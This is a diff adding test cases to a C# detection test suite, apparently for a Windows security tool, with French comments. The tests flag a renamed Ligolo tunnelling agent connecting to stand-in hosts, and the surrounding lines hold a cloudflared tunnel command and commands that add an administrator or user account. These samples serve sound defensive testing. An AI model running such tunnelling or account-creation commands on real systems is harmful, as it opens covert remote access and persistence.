@@ -55,6 +55,12 @@ internal static class ImpactTests
         suspicious("tunnel renommé", temp + "c.exe", "c.exe tunnel --no-autoupdate run --token eyJhIjoiMTIz", cmd);
         legit(@"C:\Outils\copieur.exe", "copieur.exe copy C:\\a D:\\b --verify", cmd);
 
+        // Outil d'intrusion Ligolo (labo du 24/12) : reconnu à sa commande, quel que soit son nom.
+        suspicious("porte vers un ordinateur distant", temp + "maj.exe", S("maj.exe -conn", "ect 203.0.113.9:443 -ignore", "-cert"), cmd);
+        suspicious("porte vers un ordinateur distant, écrite autrement", temp + "maj.exe", S("maj.exe --conn", "ect=relais.exemple.invalid:116", "01"), cmd);
+        legit(@"C:\Program Files\OpenSSL\bin\openssl.exe", "openssl.exe s_client -connect exemple.fr:443 -servername exemple.fr", cmd);
+        legit(@"C:\Outils\base.exe", "base.exe -connect serveur:5432 -user bob", cmd);
+
         suspicious("nouvel administrateur par une commande", Sys + "net.exe", S("net local", "group administrators support /add"), cmd);
         noted("nouveau compte par une commande", Sys + "net.exe", S("net us", "er support Azerty123 /add"), cmd);
         legit(Sys + "net.exe", "net user", cmd);
